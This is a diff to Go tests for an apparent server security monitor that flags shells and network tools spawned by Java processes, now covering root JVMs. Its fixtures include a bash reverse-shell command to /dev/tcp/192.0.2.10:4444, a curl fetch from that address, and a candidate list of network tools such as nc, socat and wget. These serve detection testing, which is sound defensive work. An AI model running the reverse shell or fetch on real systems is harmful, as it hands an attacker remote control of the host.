@@ -146,7 +146,7 @@ func TestIsJavaChildCandidate(t *testing.T) {
 		"/usr/bin/curl": true, "/usr/bin/wget": true, "/usr/bin/wget2": true, "/usr/bin/nc": true,
 		"/usr/bin/ncat": true, "/usr/bin/nc.openbsd": true, "/usr/bin/socat": true, "/usr/bin/telnet": true,
 		"/usr/bin/telnet.netkit": true, "/usr/bin/inetutils-telnet": true, "/usr/bin/tftp": true,
-		"/usr/lib/jvm/java-17-openjdk/lib/jspawnhelper": false,
+		"/usr/lib/jvm/java-17-openjdk/lib/jspawnhelper": false, "/usr/bin/java": false, "java": false,
 		"/usr/bin/git": false, "/usr/bin/python3": false, "/usr/bin/php": false,
 		"/usr/bin/curl-config": false, "/tmp/sh.bak": false, "": false,
 	}
@@ -417,7 +417,33 @@ func TestInspectJavaChild(t *testing.T) {
 			4000: {exe: "/opt/cpanel/ea-php81/root/usr/sbin/php-fpm", uid: 1001, ppid: 1, comm: "php-fpm"},
 			4100: shellChild,
 		}, start: shellStart, cached: "/usr/bin/java"},
-		{name: "root child", procs: javaTestProcs(shellChild), start: JavaChildStart{PID: 4100, PPID: 4000, UID: 0, Program: "/bin/sh", Comm: "sh"}},
+		{name: "shell from root JVM", procs: map[int]javaProc{
+			4000: {exe: testJVMExe, uid: 0, ppid: 1, comm: "java"},
+			4100: {exe: "/usr/bin/dash", uid: 0, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "id"}},
+		}, start: JavaChildStart{PID: 4100, PPID: 4000, UID: 0, Program: "/bin/sh", Comm: "sh", Thread: testJVMThread}, want: &want{
+			sev: alert.Warning, key: "uid:0:shell", message: "Java process started a shell: /bin/sh (PID 4100)",
+			contains: []string{"PID: 4100, UID: 0, program: /bin/sh, cmdline: sh -c id", "Java process: PID 4000, exe: " + testJVMExe},
+		}},
+		{name: "reverse shell from root JVM", procs: map[int]javaProc{
+			4000: {exe: testJVMExe, uid: 0, ppid: 1, comm: "java"},
+			4100: {exe: "/usr/bin/dash", uid: 0, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "bash -i >& /dev/tcp/192.0.2.10/4444 0>&1"}},
+		}, start: JavaChildStart{PID: 4100, PPID: 4000, UID: 0, Program: "/bin/sh", Comm: "sh"},
+			want: &want{sev: alert.High, key: "uid:0:payload", contains: []string{"Reason: network redirect /dev/tcp"}}},
+		{name: "root JVM gone, cached", procs: map[int]javaProc{
+			4100: {exe: "/usr/bin/dash", uid: 0, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "id"}},
+		}, start: JavaChildStart{PID: 4100, PPID: 4000, UID: 0, Program: "/bin/sh", Comm: "sh"}, cache: true, cached: "/usr/bin/java",
+			want: &want{sev: alert.Warning, key: "uid:0:shell", contains: []string{"UID: 0", "exe: /usr/bin/java"}, lookups: 1}},
+		{name: "root start, parent not a JVM", procs: map[int]javaProc{
+			4000: {exe: "/usr/sbin/crond", uid: 0, ppid: 1, comm: "crond"},
+			4100: {exe: "/usr/bin/dash", uid: 0, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "id"}},
+		}, start: JavaChildStart{PID: 4100, PPID: 4000, UID: 0, Program: "/bin/sh", Comm: "sh"}},
+		{name: "live JVM resolved through launch alias", procs: javaTestProcs(shellChild),
+			start: JavaChildStart{PID: 4100, PPID: 4000, UID: 0, Program: "/bin/sh", Comm: "sh", JVMAtExec: "/opt/launcher/java"},
+			want:  &want{sev: alert.Warning, key: "uid:0:shell", contains: []string{"exe: " + testJVMExe}, excludes: []string{"/opt/launcher/java"}}},
+		{name: "confirmed JVM exited before inspection", procs: map[int]javaProc{}, noCache: true,
+			start: JavaChildStart{PID: 4100, PPID: 4000, UID: 0, Program: "/bin/sh", Comm: "sh", JVMAtExec: "java"},
+			want:  &want{sev: alert.Warning, key: "uid:0:shell", contains: []string{"Java process: PID 4000, exe: java"}}},
+		{name: "unknown child UID", procs: javaTestProcs(shellChild), start: JavaChildStart{PID: 4100, PPID: 4000, UID: -1, Program: "/bin/sh", Comm: "sh"}},
 		{name: "init parent", procs: javaTestProcs(shellChild), start: JavaChildStart{PID: 4100, PPID: 1, UID: 1001, Program: "/bin/sh", Comm: "sh"}},
 		{name: "not a candidate", procs: javaTestProcs(javaProc{exe: "/usr/bin/git", uid: 1001, ppid: 4000, comm: "git", argv: []string{"git", "fetch"}}),
 			start: JavaChildStart{PID: 4100, PPID: 4000, UID: 1001, Program: "/usr/bin/git", Comm: "git"}},
@@ -509,17 +535,22 @@ func TestInspectJavaChild(t *testing.T) {
 }
 
 // A shell left running and the JVM it came from are found by the poller on
-// hosts without the live exec monitor; each class reports once per account.
+// hosts without the live exec monitor, a JVM running as root included; each
+// class reports once per account.
 func TestCheckJavaSpawnedShells(t *testing.T) {
 	procs := map[int]javaProc{
 		200: {exe: testJVMExe, uid: 1001, ppid: 1, comm: "java", argv: []string{"java", "-jar", "app.jar"}},
 		201: {exe: "/usr/bin/dash", uid: 1001, ppid: 200, comm: "sh", argv: []string{"sh", "-c", "id"}},
 		202: {exe: "/usr/bin/curl", uid: 1001, ppid: 200, comm: "curl", argv: []string{"curl", "-s", "http://192.0.2.10/x"}},
 		203: {exe: "/usr/bin/dash", uid: 1001, ppid: 300, comm: "sh", argv: []string{"sh", "-c", "id"}},
-		204: {exe: "/usr/bin/dash", uid: 0, ppid: 200, comm: "sh", argv: []string{"sh", "-c", "id"}},
+		204: {exe: "/usr/bin/dash", uid: 0, ppid: 400, comm: "sh", argv: []string{"sh", "-c", "id"}},
 		205: {exe: "/usr/bin/dash", uid: 1001, ppid: 200, comm: "sh", argv: []string{"sh", "-c", "id"}},
 		206: {exe: "/usr/bin/dash", uid: 1001, ppid: 200, comm: "sh", argv: []string{"/bin/sh"}},
+		207: {exe: "/usr/bin/curl", uid: 0, ppid: 400, comm: "curl", argv: []string{"curl", "-s", "http://192.0.2.10/x"}},
+		208: {exe: "/usr/bin/dash", uid: 0, ppid: 500, comm: "sh", argv: []string{"sh", "-c", "id"}},
 		300: {exe: "/opt/cpanel/ea-php81/root/usr/sbin/php-fpm", uid: 1001, ppid: 1, comm: "php-fpm"},
+		400: {exe: testJVMExe, uid: 0, ppid: 1, comm: "java", argv: []string{"java", "-jar", "app.jar"}},
+		500: {exe: "/usr/sbin/crond", uid: 0, ppid: 1, comm: "crond"},
 	}
 	withJavaProcs(t, procs)
 	got := CheckJavaSpawnedShells(context.Background(), &config.Config{}, nil)
@@ -527,8 +558,8 @@ func TestCheckJavaSpawnedShells(t *testing.T) {
 	for _, f := range got {
 		byKey[f.DedupKey] = f
 	}
-	if len(got) != 3 || len(byKey) != 3 {
-		t.Fatalf("findings %+v, want three distinct keys", got)
+	if len(got) != 5 || len(byKey) != 5 {
+		t.Fatalf("findings %+v, want five distinct keys", got)
 	}
 	for key, want := range map[string]struct {
 		sev alert.Severity
@@ -537,6 +568,8 @@ func TestCheckJavaSpawnedShells(t *testing.T) {
 		"uid:1001:shell":     {alert.Warning, 201},
 		"uid:1001:tool:curl": {alert.High, 202},
 		"uid:1001:payload":   {alert.High, 206},
+		"uid:0:shell":        {alert.Warning, 204},
+		"uid:0:tool:curl":    {alert.High, 207},
 	} {
 		f, ok := byKey[key]
 		if !ok || f.Severity != want.sev || f.PID != want.pid {
@@ -576,7 +609,7 @@ func TestJavaSpawnedShellFindingStampsOwner(t *testing.T) {
 	root := t.TempDir()
 	withAccountHomeRoots(t, root)
 	writePasswdFixture(t, root)
-	for uid, owner := range map[int]string{1001: "alice", 1002: "bob", 65534: "", 4242: ""} {
+	for uid, owner := range map[int]string{1001: "alice", 1002: "bob", 65534: "", 4242: "", 0: ""} {
 		withJavaProcs(t, map[int]javaProc{
 			4000: {exe: testJVMExe, uid: uid, ppid: 1, comm: "java"},
 			4100: {exe: "/usr/bin/dash", uid: uid, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "cd " + filepath.Join(root, "alice", "project")}},
@@ -588,6 +621,21 @@ func TestJavaSpawnedShellFindingStampsOwner(t *testing.T) {
 		if f.TenantID != owner || f.Process.Account != owner || extractAccountFromFinding(*f) != owner {
 			t.Errorf("uid %d: tenant %q, correlation owner %q, want %q", uid, f.TenantID, extractAccountFromFinding(*f), owner)
 		}
+	}
+}
+
+// A second login for uid 0 can have a home under the hosting root.
+func TestJavaRootLoginStaysUnattributed(t *testing.T) {
+	root := t.TempDir()
+	withAccountHomeRoots(t, root)
+	passwd := filepath.Join(t.TempDir(), "passwd")
+	if err := os.WriteFile(passwd, []byte("operator:x:0:0::"+filepath.Join(root, "operator")+":/bin/sh\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(swapDefaultUIDCacheForTest(passwd))
+	f := javaChildFinding(JavaChildStart{PID: 20, PPID: 10, UID: 0, Program: "/bin/sh"}, testJVMExe, nil, javaVerdict{severity: alert.Warning, class: "shell"})
+	if f.Process.User != "operator" || f.TenantID != "" || f.Process.Account != "" || extractAccountFromFinding(*f) != "" {
+		t.Fatalf("uid 0 attributed to a hosting account: %+v", f.Process)
 	}
 }
 
